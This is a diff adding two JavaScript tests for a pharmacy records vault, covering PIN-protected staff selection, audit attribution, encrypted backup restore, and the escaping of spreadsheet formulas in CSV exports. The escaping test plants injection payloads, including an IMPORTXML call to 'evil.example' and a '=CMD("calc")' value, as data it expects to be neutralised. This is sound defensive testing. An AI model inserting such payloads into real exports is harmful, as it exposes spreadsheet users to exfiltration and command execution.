@@ -3857,3 +3857,179 @@ test('suivi.js pauses interval when hidden, adapts poll interval on backoff, and
     await fs.rm(dir, { recursive: true, force: true });
   }
 });
+
+test('4A: PharmacyVault staff roster (PBKDF2 PIN), read access attribution, art. 265 register and CSV formula escaping', async () => {
+  const store = createSharedMemoryStore();
+  const adapter = new MemoryVaultAdapter(store, 'RosterTest');
+  const modules = { crypto: vaultCrypto, metrics: clinicalMetrics, definitions: { fr: standaloneDefinition('fr') } };
+  const pass = 'passphrase-equipe-2026';
+  const { vault } = await PharmacyVault.create({
+    adapter,
+    pharmacy: { name: 'Pharmacie Équipe Test', phone: '5145550101', address: '100 Rue Principale, Montréal, QC H2X 1Y4' },
+    passphrase: pass,
+    iterations: 310_000,
+    modules,
+    idleTimeoutMs: 0,
+  });
+
+  assert.equal(vault.requiresStaffSelection(), false);
+  await assert.rejects(
+    vault.upsertStaffMember({ name: 'Trop Court', pin: '12' }),
+    /staff-pin-too-short/,
+  );
+
+  const ph = await vault.upsertStaffMember({
+    name: 'Marie-Claude Tremblay',
+    role: 'pharmacist',
+    initials: 'mct',
+    licenseNumber: '214567',
+    pin: '4829',
+  });
+  assert.equal(ph.initials, 'MCT');
+  assert.equal(ph.hasPin, true);
+  assert.equal('pinHash' in ph, false);
+  assert.equal('pinSalt' in ph, false);
+  assert.equal(vault.requiresStaffSelection(), true);
+
+  await assert.rejects(
+    vault.selectStaffMember(ph.id, { pin: '9999' }),
+    /staff-pin-invalid/,
+  );
+  assert.equal(vault.requiresStaffSelection(), true);
+
+  const selectedActor = await vault.selectStaffMember(ph.id, { pin: '4829' });
+  assert.equal(selectedActor.name, 'Marie-Claude Tremblay');
+  assert.equal(vault.requiresStaffSelection(), false);
+
+  const created = await vault.dispatch('pharmacy-case-create', {
+    firstName: 'Jean',
+    lastName: 'Fictif',
+    phone: '5145550188',
+    reason: 'Renouvellement fictif',
+  });
+  assert.equal(created.ok, true);
+  await vault.recordAccess('case.view', created.id, 'C001');
+
+  const upsertAudit = vault.auditLog.find((e) => e.type === 'case.upsert' && e.entityId === created.id);
+  const viewAudit = vault.auditLog.find((e) => e.type === 'audit.access' && e.entityId === created.id);
+  assert.equal(upsertAudit?.actorName, 'Marie-Claude Tremblay');
+  assert.equal(upsertAudit?.actorRole, 'pharmacist');
+  assert.equal(upsertAudit?.actorLicense, '214567');
+  assert.equal(viewAudit?.actorId, ph.id);
+  assert.equal(viewAudit?.action, 'case.view');
+  assert.equal(viewAudit?.detail, 'C001');
+
+  // Test CSV formula-injection neutralization across both audit & art. 265 exports.
+  await vault.recordAccess('case.view', created.id, '=IMPORTXML("https://evil.example")');
+  await vault.recordCommunication({
+    caseId: created.id,
+    caseCode: 'C001',
+    channel: 'fax-transfer',
+    recipient: '=CMD("calc")',
+    legalBasis: '-2+3',
+    purpose: '+1+1',
+    depersonalized: false,
+    notes: '@SUM(A1)',
+  });
+
+  const auditCsv = vault.exportAuditLogCsv();
+  assert.match(auditCsv, /"'=IMPORTXML\(""https:\/\/evil\.example""\)"/);
+  const commCsv = vault.exportCommunicationsRegisterCsv();
+  assert.match(commCsv, /"'=CMD\(""calc""\)"/);
+  assert.match(commCsv, /"'-2\+3"/);
+  assert.match(commCsv, /"'\+1\+1"/);
+  assert.match(commCsv, /"'@SUM\(A1\)"/);
+  assert.equal(JSON.parse(vault.exportCommunicationsRegisterJson()).length, 1);
+
+  vault.lock('done');
+  assert.equal(vault.staffRoster.length, 0);
+  assert.equal(vault.activeActor, null);
+
+  const unlocked = await PharmacyVault.unlock({ adapter, secret: pass, modules, idleTimeoutMs: 0 });
+  assert.equal(unlocked.listStaffMembers().length, 1);
+  assert.equal(unlocked.requiresStaffSelection(), true);
+  assert.equal(unlocked.communicationsLog.length, 1);
+  const reSelected = await unlocked.selectStaffMember(ph.id, { pin: '4829' });
+  assert.equal(reSelected.id, ph.id);
+
+  await unlocked.deactivateStaffMember(ph.id);
+  assert.equal(unlocked.activeActor, null);
+  assert.equal(unlocked.listStaffMembers().length, 0);
+  unlocked.lock('done');
+});
+
+test('4A: PharmacyVault preserves uncapped >1200 auditLog entries across snapshot and encrypted backup merge/replace', async () => {
+  const storeA = createSharedMemoryStore();
+  const adapterA = new MemoryVaultAdapter(storeA, 'UncappedA');
+  const modules = { crypto: vaultCrypto, metrics: clinicalMetrics, definitions: { fr: standaloneDefinition('fr') } };
+  const pass = 'passphrase-uncapped-2026';
+  const { vault: vaultA } = await PharmacyVault.create({
+    adapter: adapterA,
+    pharmacy: { name: 'Pharmacie Audit Complet', phone: '5145550102', address: '200 Rue Principale, Montréal, QC H2X 1Y4' },
+    passphrase: pass,
+    iterations: 310_000,
+    modules,
+    compactThreshold: 5000,
+    idleTimeoutMs: 0,
+  });
+
+  await vaultA.upsertStaffMember({ name: 'Sophie ATP', role: 'atp', initials: 'SA' });
+  await vaultA.recordCommunication({
+    channel: 'ai-clinical',
+    recipient: 'AWS Bedrock Canada',
+    legalBasis: 'Art. 265 LRSSS',
+    purpose: 'Analyse dépersonnalisée',
+    depersonalized: true,
+  });
+
+  const baseTs = Date.now() - 2_000_000;
+  for (let i = 0; i < 1250; i += 1) {
+    vaultA.applyEvent({
+      id: `evt_uncapped_${i}`,
+      ts: baseTs + i,
+      deviceId: vaultA.deviceId,
+      actor: { id: 's1', name: 'Sophie ATP', role: 'atp', initials: 'SA', licenseNumber: '' },
+      type: 'audit.access',
+      entityId: `case_${i}`,
+      payload: { action: 'case.view', detail: `Dossier ${i}` },
+    });
+  }
+  assert.ok(vaultA.auditLog.length >= 1250);
+
+  const plainSnap = vaultA.exportPlainState();
+  assert.equal(plainSnap.auditLog.length, vaultA.auditLog.length, 'snapshot must not cap auditLog at 500');
+  await vaultA.compactNow();
+  assert.ok(vaultA.auditLog.length >= 1250, 'compaction must not cap auditLog at 1000');
+
+  const backupJson = await vaultA.exportBackup(pass, 310_000);
+  vaultA.lock('done');
+
+  const storeB = createSharedMemoryStore();
+  const adapterB = new MemoryVaultAdapter(storeB, 'UncappedB');
+  const { vault: vaultB } = await PharmacyVault.create({
+    adapter: adapterB,
+    pharmacy: { name: 'Pharmacie Audit Cible', phone: '5145550103', address: '300 Rue Principale, Montréal, QC H2X 1Y4' },
+    passphrase: pass,
+    iterations: 310_000,
+    modules,
+    idleTimeoutMs: 0,
+  });
+  await vaultB.recordCommunication({
+    channel: 'fax-transfer',
+    recipient: 'Clinique locale',
+    legalBasis: 'Consentement patient',
+    purpose: 'Transfert local',
+    depersonalized: false,
+  });
+
+  await vaultB.restoreBackup(backupJson, pass, { mode: 'merge' });
+  assert.ok(vaultB.auditLog.length >= 1250, 'merge restore preserves >1200 audit entries');
+  assert.equal(vaultB.communicationsLog.length, 2, 'merge restore preserves both art. 265 logs');
+  assert.equal(vaultB.staffRoster.length, 1);
+
+  await vaultB.restoreBackup(backupJson, pass, { mode: 'replace' });
+  assert.ok(vaultB.auditLog.length >= 1250, 'replace restore preserves >1200 audit entries');
+  assert.equal(vaultB.communicationsLog.length, 1);
+  assert.equal(vaultB.staffRoster.length, 1);
+  vaultB.lock('done');
+});
